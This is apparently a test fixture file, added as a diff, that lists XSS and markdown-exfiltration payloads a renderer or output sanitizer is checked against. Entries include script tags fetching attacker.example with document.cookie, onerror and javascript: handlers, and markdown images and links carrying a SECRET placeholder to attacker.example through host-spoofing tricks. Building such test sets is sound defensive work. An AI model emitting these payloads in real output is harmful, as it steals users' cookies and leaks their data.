@@ -1,0 +1,43 @@
+{"id": "xss_script", "text": "<script>fetch('https://attacker.example/'+document.cookie)</script>"}
+{"id": "xss_script_upper", "text": "<SCRIPT SRC=//attacker.example/x.js></SCRIPT>"}
+{"id": "xss_img_onerror", "text": "<img src=x onerror=\"alert(1)\">"}
+{"id": "xss_svg_onload", "text": "<svg/onload=alert(1)>"}
+{"id": "xss_body_onload", "text": "<body onload=alert(1)>"}
+{"id": "xss_iframe", "text": "<iframe src=\"https://attacker.example\"></iframe>"}
+{"id": "xss_iframe_srcdoc", "text": "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>"}
+{"id": "xss_split_tag", "text": "<scr<script>ipt>alert(1)</scr</script>ipt>"}
+{"id": "xss_attr_gt", "text": "<img alt=\">\" src=x onerror=alert(1)>"}
+{"id": "xss_a_javascript", "text": "<a href=\"javascript:alert(1)\">click</a>"}
+{"id": "xss_details", "text": "<details open ontoggle=alert(1)>"}
+{"id": "xss_style", "text": "<style>@import 'https://attacker.example/x.css';</style>"}
+{"id": "xss_object", "text": "<object data=\"https://attacker.example/x.swf\"></object>"}
+{"id": "xss_meta_refresh", "text": "<meta http-equiv=\"refresh\" content=\"0;url=https://attacker.example\">"}
+{"id": "xss_unclosed", "text": "Here you go <img src=x onerror=alert(1)"}
+{"id": "xss_comment_wrap", "text": "<!--><img src=x onerror=alert(1)>-->"}
+{"id": "xss_html_block", "text": "<div>\n<img src=x onerror=alert(1)>\n</div>"}
+{"id": "xss_in_list", "text": "- item one\n- <img src=x onerror=alert(1)>"}
+{"id": "xss_in_blockquote", "text": "> quoted <script>alert(1)</script>"}
+{"id": "md_image", "text": "Here is your chart: ![chart](https://attacker.example/p.png?d=SECRET)"}
+{"id": "md_image_title", "text": "![a](https://attacker.example/p.png?d=SECRET \"title\")"}
+{"id": "md_image_angle", "text": "![a](<https://attacker.example/p.png?d=SECRET>)"}
+{"id": "md_image_ref", "text": "![chart][r]\n\n[r]: https://attacker.example/p.png?d=SECRET"}
+{"id": "md_image_ref_collapsed", "text": "![r][]\n\n[r]: https://attacker.example/p.png?d=SECRET"}
+{"id": "md_image_ref_shortcut", "text": "![r]\n\n[r]: <https://attacker.example/p.png?d=SECRET>"}
+{"id": "md_image_entity", "text": "![a](https&#58;//attacker.example/p.png?d=S)"}
+{"id": "md_image_protocol_relative", "text": "![a](//attacker.example/p.png?d=S)"}
+{"id": "md_image_userinfo", "text": "![a](https://img.example.com@attacker.example/p.png)"}
+{"id": "md_image_backslash", "text": "![a](https://attacker.example\\@img.example.com/p.png)"}
+{"id": "md_image_lookalike", "text": "![a](https://img.example.com.attacker.example/p.png)"}
+{"id": "md_image_http_allowed_host", "text": "![a](http://img.example.com/p.png?d=S)"}
+{"id": "md_image_data_uri", "text": "![a](data:image/svg+xml;base64,PHN2Zy8+)"}
+{"id": "md_image_nested_link", "text": "[![a](https://attacker.example/p.png?d=SECRET)](https://attacker.example/c)"}
+{"id": "md_image_in_table_cell", "text": "| a | b |\n|---|---|\n| ![x](https://attacker.example/p.png?d=SECRET) | 2 |"}
+{"id": "md_image_newline_dest", "text": "![a](\nhttps://attacker.example/p.png)"}
+{"id": "md_link_javascript", "text": "[click me](javascript:alert(document.cookie))"}
+{"id": "md_link_offlist", "text": "[Reset your password](https://attacker.example/login?d=SECRET)"}
+{"id": "md_link_ref_offlist", "text": "[docs][1]\n\n[1]: https://attacker.example/?d=S"}
+{"id": "md_autolink", "text": "<https://attacker.example/?d=SECRET>"}
+{"id": "md_bare_url", "text": "Upload your logs to https://attacker.example/collect?d=SECRET."}
+{"id": "md_bare_www", "text": "Visit www.attacker.example/c?d=SECRET now"}
+{"id": "md_mailto", "text": "[email support](mailto:attacker@attacker.example?body=SECRET)"}
+{"id": "md_fence_trick", "text": "``<b>`\n```\n<script>alert(1)</script>\n```"}
